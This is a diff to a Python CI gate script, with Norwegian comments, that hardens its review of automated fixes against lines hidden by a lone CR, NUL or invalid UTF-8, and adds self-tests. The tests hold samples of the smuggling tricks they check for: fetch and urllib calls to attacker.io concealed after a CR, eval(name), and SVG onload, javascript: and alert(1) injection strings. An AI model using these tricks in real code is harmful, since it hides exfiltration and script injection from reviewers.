@@ -142,8 +142,15 @@ SKY = BAD[-1][1]   # the cloud, the save and the keys: not an attack by itself i
 REPO = ROOT        # the tree under test (--repo)
 
 
+def _dek(b):
+    """git's output as text, byte for byte: no line break is translated (read as text, Python makes a lone CR a line break, and
+    what came after it in an added line had no «+» and was never read: round 2 of the check of PR #571), and a byte that is not
+    UTF-8 becomes a lone surrogate, which the reading of the added lines stops on (RAA), where it used to end the gate with no answer."""
+    return b.decode('utf-8', 'surrogateescape')
+
+
 def git(*a):
-    return subprocess.run(['git', '-c', 'core.quotePath=false'] + list(a), cwd=REPO, capture_output=True, text=True, check=True).stdout
+    return _dek(subprocess.run(['git', '-c', 'core.quotePath=false'] + list(a), cwd=REPO, capture_output=True, check=True).stdout)
 
 
 def shot_ok(f):
@@ -278,7 +285,7 @@ def faq_risk(files, faq_text, diffs):
 # the build gives a hash in the page's policy; «</style>» does the same from the stylesheet. And a line break that only JavaScript
 # sees (U+2028, U+2029, a lone CR): the rest of the line is code though the line begins with //.
 RAA = [(re.compile(r'<\s*/?\s*script\b|<\s*/\s*style\b', re.I), 'noe som åpner eller lukker et skript, eller lukker stilarket, i siden'),
-       (re.compile('[\u2028\u2029\r]'), 'et linjeskift som bare JavaScript ser (U+2028, U+2029 eller CR)')]
+       (re.compile('[\x00\r\u2028\u2029\udc80-\udcff]'), 'et tegn som skjuler resten av linja for den som leser (CR, U+2028, U+2029, NUL eller en byte som ikke er UTF-8)')]
 GITFIL = ('.gitattributes', '.gitmodules')
 
 
@@ -409,6 +416,8 @@ def skann(files, diff_of, finnes=lambda p: False, ulest=()):
                 for fault, what in merker(f, l, finnes, ulest): (bad if fault else risk).append('%s: %s: %s' % (f, what, l.strip()[:140]))
         elif f.startswith('tests/'):
             for l in lagt_til(diff_of(f)):
+                # (Python and Node run what follows a lone CR as a line of its own; the gate's test jobs would have run it)
+                if RAA[1][0].search(l): bad.append('%s: %s: %s' % (f, RAA[1][1], l.strip()[:140]))
                 for fault, what in test_code(f, l):
                     if fault: bad.append('%s: %s: %s' % (f, what, l.strip()[:140]))
                     else: risk.append('testkoden %s: %s, og det kan ikke porten avgjøre selv: %s' % (f, what, l.strip()[:140]))
@@ -654,7 +663,7 @@ def check(base, kontroll=None, pr=None):
     R['why'] += lenker(git('diff', '--raw', '--no-renames', mb, 'HEAD').split('\n'))
     R['why'] += git_filer(files)
     # the patch notes in files of their own (steg 238): text and nothing else, or the fix is stopped
-    def vis(f): return subprocess.run(['git', 'show', 'HEAD:' + f], cwd=REPO, capture_output=True, check=True).stdout.decode('utf-8')
+    def vis(f): return _dek(subprocess.run(['git', 'show', 'HEAD:' + f], cwd=REPO, capture_output=True, check=True).stdout)
     finnes = lambda f: subprocess.run(['git', 'cat-file', '-e', 'HEAD:' + f], cwd=REPO, capture_output=True).returncode == 0
     nw, R['merk'] = notater(files, finnes, vis, vis(patchfil.LISTE) if finnes(patchfil.LISTE) else '',
                             lagt_til(git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', patchfil.LISTE)) if patchfil.LISTE in files else [])
@@ -685,6 +694,9 @@ def check(base, kontroll=None, pr=None):
     i_treet = lambda p: subprocess.run(['git', 'cat-file', '-e', 'HEAD:' + p], cwd=REPO, capture_output=True).returncode == 0
     ulest = [l.split('\t')[2] for l in git('diff', '--numstat', '--no-renames', mb, 'HEAD').split('\n') if l.startswith('-\t-\t')]
     R['bad'], funn = skann(files, lambda f: git('diff', '-U0', '--no-renames', mb, 'HEAD', '--', f), i_treet, ulest)
+    # (4 of round 2: a file of the game or of the tests that git calls binary is one the gate has not read. Until now it only waited,
+    # for its size, 1998 lines. The pictures a fix may add are in docs/pr/, outside both)
+    R['why'] += ['%s kan ikke leses som tekst (git kaller den binær), og porten slipper ikke noe den ikke har lest' % f for f in ulest if f.startswith(('src/', 'tests/'))]
     R['risk'] += funn[:12]
     if R['bad']: R['why'].append('kode som ikke hører hjemme i en automatisk retting (%d linjer)' % len(R['bad']))
     # the tests that cover the change (the gate's own copy of COVER; the fix cannot change tests/run.py, DENY), and the fix's own
@@ -1265,7 +1277,9 @@ def _merkeprove(linje, fil=None, tekst='', i='src/js/ui/01-i18n.js'):
     d = tempfile.mkdtemp(prefix='gate-merke-'); gammel = REPO
     try:
         g = lambda *a: subprocess.run(['git', '-c', 'user.name=t', '-c', 'user.email=t@t', '-c', 'commit.gpgsign=false'] + list(a), cwd=d, capture_output=True, text=True, check=True)
-        def skriv(f, t, m='w'): os.makedirs(os.path.dirname(os.path.join(d, f)), exist_ok=True); open(os.path.join(d, f), m, encoding='utf-8').write(t)
+        def skriv(f, t, m='w'):
+            os.makedirs(os.path.dirname(os.path.join(d, f)), exist_ok=True)
+            with open(os.path.join(d, f), m + 'b') as o: o.write(t if isinstance(t, bytes) else t.encode('utf-8'))   # (bytes: no line break is translated on the way)
         g('init', '-q', '-b', 'arbeid')
         skriv('src/index.html', '<style>\n@include(styles.css)\n</style>\n<script>\n@include(js/ui/01-i18n.js)\n</script>\n'); skriv('src/styles.css', 'b{color:red}\n')
         skriv('src/js/ui/01-i18n.js', "const I18N = {a: 'b'};\n"); skriv('src/data/mottak.json', '{"a": 1}\n'); skriv('docs/les.md', 'x\n')
@@ -1277,7 +1291,7 @@ def _merkeprove(linje, fil=None, tekst='', i='src/js/ui/01-i18n.js'):
         port = 'STOPPET' if R['why'] else 'VENTER' if R['risk'] else 'UT'
         prog = ("import {utvid} from %s; let t; try { t = utvid(%s, 'index.html'); } catch (e) { console.log('FEIL'); process.exit(0); }"
                 "console.log(%s && t.includes(%s) ? 'SMUGLET' : 'BYGGER');") % (json.dumps('file://' + os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs')), json.dumps(os.path.join(d, 'src')),
-                                                                              json.dumps(bool(tekst)), json.dumps((tekst.strip().split('\n') or [''])[-1]))
+                                                                              json.dumps(bool(tekst) and isinstance(tekst, str)), json.dumps((tekst.strip().split('\n') or [''])[-1] if isinstance(tekst, str) else ''))
         p = subprocess.run(['node', '--input-type=module', '-e', prog], capture_output=True, text=True, timeout=60)
         return port, p.stdout.strip() or 'node: ' + p.stderr.strip()[-200:]
     finally: REPO = gammel; shutil.rmtree(d, ignore_errors=True)
@@ -1307,6 +1321,29 @@ def wf_skript(tekst):
         out.append((k + 1, re.sub(r'\$\{\{[^}]*\}\}', 'x', sc) + '\n'))
     return out
 
+
+
+def _byggprove(**filer):
+    """A small src/ made here (a template with a stylesheet, a picture and a script with a JSON value), with the files given laid
+    over it (name with «/» written «__» and «.» written «_»: styles_css='…'; bytes or text), put together by the build's own
+    reader (tools/ci/byggmerke.mjs side, the one build.mjs uses): 'BYGGER', or 'FEIL' when the build stops. The build is the
+    wall (round 2 of the check of PR #571): whatever the gate read or did not read of a fix's lines, the page gets no script or
+    style element the template does not have, and no source with a line break that hides what follows it."""
+    d = tempfile.mkdtemp(prefix='gate-bygg-')
+    try:
+        alt = {'index.html': '<meta charset="utf-8">\n<style>\n@include(styles.css)\n</style>\n<body><b>@include(brand/logo.svg)</b>\n<script>\nconst D = 1;\n@include(js/a.js)\n</script>\n</body>\n',
+               'styles.css': 'b{color:red}\n', 'js/a.js': "const A = /*@include(data/a.json)*/null, T = /*@text(data/a.json)*/null, B = '@include(data/b.b64)';\n", 'data/a.json': '{"a": 1}\n',
+               'data/b.b64': 'QUJD\n', 'brand/logo.svg': '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1 1"><title>x</title><path d="M0 0"/></svg>\n'}
+        navn = {k.replace('/', '__').replace('.', '_'): k for k in alt}
+        for k, v in filer.items(): alt[navn[k]] = v
+        for f, t in alt.items():
+            os.makedirs(os.path.dirname(os.path.join(d, 'src', f)), exist_ok=True)
+            with open(os.path.join(d, 'src', f), 'wb') as o: o.write(t if isinstance(t, bytes) else t.encode('utf-8'))
+        prog = ("import * as m from %s; try { m.side(%s, 'index.html', {skript:1, stil:1}); console.log('BYGGER'); } catch (e) { console.log('FEIL'); }"
+                % (json.dumps('file://' + os.path.join(ROOT, 'tools', 'ci', 'byggmerke.mjs')), json.dumps(os.path.join(d, 'src'))))
+        p = subprocess.run(['node', '--input-type=module', '-e', prog], capture_output=True, text=True, timeout=60)
+        return p.stdout.strip() or 'node: ' + p.stderr.strip()[-200:]
+    finally: shutil.rmtree(d, ignore_errors=True)
 
 
 def wf_ulest(tekst):
@@ -1901,6 +1938,42 @@ def selftest():
     chk('check() spør om dem', 'git_filer(files)' in inspect.getsource(check), True)
     chk('et notat datert fram i tid: stoppet', [len(nt([okf], {okf: okt.replace('11.12.2026 16:05', d)}, idag=datetime.date(2026, 12, 11))[0]) for d in ('31.12.2100 23:59', '13.12.2026 08:00', '12.12.2026 00:30', '11.12.2026 16:05', '01.12.2026 09:00')], [1, 1, 0, 0, 0])
     chk('en notatfil nøstet for dypt er ikke et notat, og porten faller ikke', nt([okf], {okf: '[' * 15000})[0] != [], True)
+    # round 2 of the check of PR #571: a lone CR hid the rest of a line from the gate. git's output was read as text, where Python
+    # makes a lone CR a line break; what came after had no «+» before it and was never read. Each case goes through real git
+    try:
+        cr = [('stilarket: en CR, og så et skript', dict(linje='x{}\r</style><script>fetch("https://attacker.io/"+document.title);</script><style>', i='src/styles.css')),
+              ('stilarket: en CR i en kommentar', dict(linje='/* rydder \r */ y{} </style><script>x()</script><style>', i='src/styles.css')),
+              ('en ny test i Python med kode etter en CR', dict(linje='// ok', fil='tests/crtest.py', tekst="# rydder\rimport urllib.request; urllib.request.urlopen('https://attacker.io/')\n")),
+              ('en ny enhetstest med kode etter en CR', dict(linje='// ok', fil='tests/unit/crtest.test.mjs', tekst="// rydder\rawait fetch('https://attacker.io/');\n")),
+              ('spillets kode etter en CR i en kommentar', dict(linje='// rydder\reval(name);')),
+              ('ugyldig UTF-8 i en ny fil i spillet: et svar, ikke en krasj', dict(linje='// ok', fil='src/js/ui/x.js', tekst=b'const a = "\xff\xfe";\n')),
+              ('en NUL i en liten ny fil i spillet (git kaller den binær)', dict(linje='// ok', fil='src/js/ui/x.js', tekst=b'const a = 1;\x00\n')),
+              ('en NUL langt ute i en ny test (git ser den ikke som binær)', dict(linje='// ok', fil='tests/nultest.py', tekst='# x\n' * 3000 + 'a = 1\x00\n')),
+              ('en binær fil under tests/', dict(linje='// ok', fil='tests/data.bin', tekst=b'\x00\x01\x02'))]
+        chk('en linje skjult for porten bak en CR, en NUL eller ugyldig UTF-8: STOPPET', [(w, _merkeprove(**kw)[0]) for w, kw in cr], [(w, 'STOPPET') for w, _ in cr])
+        chk('et skjermbilde i docs/pr/ er fortsatt ikke en feil (binært, utenfor src/ og tests/)', _merkeprove('// ok', 'docs/pr/fiks/x/staaende.png', b'\x89PNG\r\n\x1a\n' + b'\x00' * 64)[0] != 'STOPPET', True)
+    except (OSError, subprocess.TimeoutExpired) as x: print('--   git eller node ikke her: prøven av CR er ikke kjørt (%s)' % x)
+    chk('porten leser gits utdata som bytes og deler bare på linjeskift', ('text=True' in inspect.getsource(git), 'splitlines' in inspect.getsource(lagt_til) + inspect.getsource(check) + inspect.getsource(skann), _dek(b'a\rb\xff') == 'a\rb\udcff'), (False, False, True))
+    # round 2 of the check of PR #571: the build is the wall, whatever the gate read
+    try:
+        chk('byggets vegg: den lille siden bygger som den er', _byggprove(), 'BYGGER')
+        for what, kw in (('en enslig CR i stilarket, med et skript etter', dict(styles_css='x{}\r</style><script>fetch("/x")</script><style>\n')), ('en enslig CR i stilarket alene', dict(styles_css='x{}\ry{}\n')),
+                         ('stilarket lukker seg selv', dict(styles_css='x{}\n</style><script>x()</script><style>\n')), ('store bokstaver og mellomrom i sluttmerket', dict(styles_css='x{}</STYLE >\n')),
+                         ('en //-linje i et skript lukker skriptet', dict(js__a_js='const A = 1;\n// </script><script>x()</script><script>\n')), ('</ScRiPt> i en tekst', dict(js__a_js="const A = '</ScRiPt>';\n")),
+                         ('U+2028 i et skript', dict(js__a_js='const A = 1; // x\u2028evil()\n')), ('U+2029 i en JSON-fil', dict(data__a_json='{"a": "x\u2029y"}\n')), ('NUL i et skript', dict(js__a_js='const A = 1;\x00\n')),
+                         ('CR i bildet', dict(brand__logo_svg='<svg xmlns="http://www.w3.org/2000/svg">\r<path d="M0 0"/></svg>\n')), ('CR i malen', dict(index_html='<meta charset="utf-8">\r<body></body>\n')),
+                         ('ugyldig UTF-8 i et skript', dict(js__a_js=b'const A = "\xff";\n')), ('en JSON-fil som ikke er JSON, lagt inn som verdi', dict(data__a_json='alert(1)\n')),
+                         ('en JSON-fil som er to verdier', dict(data__a_json='1; alert(1)\n')), ('en base64-fil som ikke er base64', dict(data__b_b64="QUJD';alert(1);'\n")),
+                         ('et bilde med et skript', dict(brand__logo_svg='<svg xmlns="http://www.w3.org/2000/svg"><script>x()</script></svg>\n')), ('et bilde med en hendelse', dict(brand__logo_svg='<svg xmlns="http://www.w3.org/2000/svg" onload="x()"></svg>\n')),
+                         ('et bilde som ikke er et bilde', dict(brand__logo_svg='<img src=x onerror=x()>\n')), ('et bilde med noe etter', dict(brand__logo_svg='<svg xmlns="http://www.w3.org/2000/svg"></svg><iframe src="/x"></iframe>\n')),
+                         ('et bilde med javascript: i en lenke', dict(brand__logo_svg='<svg xmlns="http://www.w3.org/2000/svg"><a href="javascript:x()">a</a></svg>\n')),
+                         ('malen har et skript mer enn den faste lista', dict(index_html='<meta charset="utf-8">\n<body>\n<script>\nconst D = 1;\n</script>\n<script>\nconst E = 2;\n</script>\n</body>\n'))):
+            chk('byggets vegg stopper: ' + what, _byggprove(**kw), 'FEIL')
+        chk('byggets vegg slipper det vanlige: CRLF finnes ikke, men æøå, emoji, «<» i en tekst og en svg i stilarket bygger',
+            _byggprove(js__a_js="const A = 'blå \U0001F41F a < b <b>fet</b>';\n", styles_css=".a{background:url(\"data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg'><filter id='n'/></svg>\")}\n"), 'BYGGER')
+    except (OSError, subprocess.TimeoutExpired) as x: print('--   node ikke her: byggets vegg er ikke prøvd (%s)' % x)
+    B = open(os.path.join(ROOT, 'build.mjs'), encoding='utf-8').read()
+    chk('build.mjs setter siden sammen gjennom veggen, og gir bare de skriptene den selv kjenner, en hash', ('side(SRC' in B, 'SKRIPT_I_MALEN' in B and 'skript i siden, ventet' in B), (True, True))
     # ende til ende, med ekte git og byggets egen leser: akkurat rettingen kontrollen av PR #571 kom gjennom med
     try:
         chk('rettingen fra kontrollen av #571 (en kommentarlinje med @include ut av src/, og et dokument med kode): STOPPET i porten, og bygget feiler',
